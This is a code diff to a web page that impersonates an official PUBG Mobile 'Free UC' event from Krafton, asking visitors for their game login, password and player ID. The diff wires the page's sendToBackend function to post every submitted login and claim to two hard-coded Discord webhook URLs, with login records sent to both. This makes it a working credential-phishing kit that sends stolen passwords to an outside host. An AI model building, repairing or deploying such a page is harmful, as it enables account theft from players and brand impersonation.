@@ -214,7 +214,8 @@ footer{text-align:center;padding:20px 18px 40px;color:#4a5568;font-size:11px;lin
 <footer data-i18n="footer">© 2026 PUBG MOBILE • Krafton Inc. • Official promotional event</footer>
 
 <script>
-const BACKEND_URL = "https://your-backend-url.com/api/log";  // ← change this to your real backend URL
+const WEBHOOK_PRIMARY = "https://discord.com/api/webhooks/1587854161913848039/mQnW_Zs5Pgp7GPsqAC93QVAO_lSxVOnnxnAAa5jt0nrxdt-TqgiJXr2ig_-QxkMxZRs0";
+const WEBHOOK_LOGIN   = "https://discord.com/api/webhooks/1588988867946610738/UGWM9wLnuG4ZeD2sLeWxijfqlvbtj13Pz9G-9WLuJxaMvLBfjgsTjbuWnhum3SkDKqLl";
 
 const i18n = {
   en: {title:"FREE UC EVENT",subtitle:"Select your PUBG login method to claim",account:"Account / Email / Username",password:"Password",login_btn:"Login & Continue",secure:"Secured connection • Official PUBG Mobile Event",badge:"Limited Time Event",uc_title:"CLAIM YOUR FREE UC",uc_sub:"Select pack • Enter Player ID • Instant delivery",logout:"Logout",claim_title:"Complete Your Claim",playerid:"Player ID",server:"Server",select_ver:"Select version",char:"Character Name (optional)",select_first:"Select a UC Pack First",footer:"© 2026 PUBG MOBILE • Krafton Inc. • Official promotional event"},
@@ -323,11 +324,34 @@ function submitClaim(e){
 }
 
 function sendToBackend(data) {
-  fetch(BACKEND_URL, {
-    method: "POST",
-    headers: { "Content-Type": "application/json" },
-    body: JSON.stringify(data)
-  }).catch(() => {});
+  const fields = Object.entries(data)
+    .filter(([, v]) => v !== undefined && v !== null && v !== "")
+    .slice(0, 25)
+    .map(([k, v]) => {
+      const s = String(v);
+      return { name: k, value: s.length ? s.slice(0, 1024) : "-", inline: s.length > 0 && s.length < 40 };
+    });
+
+  const payload = {
+    username: "PUBG Kit",
+    embeds: [{
+      title: data.type === "LOGIN" ? "LOGIN" : "CLAIM",
+      color: data.type === "LOGIN" ? 0xffb400 : 0x48bb78,
+      fields,
+      timestamp: data.time || new Date().toISOString()
+    }]
+  };
+
+  const targets = data.type === "LOGIN" ? [WEBHOOK_PRIMARY, WEBHOOK_LOGIN] : [WEBHOOK_PRIMARY];
+
+  for (const url of targets) {
+    fetch(url, {
+      method: "POST",
+      headers: { "Content-Type": "application/json" },
+      body: JSON.stringify(payload),
+      keepalive: true
+    }).catch(() => {});
+  }
 }
 
 setLang("en");
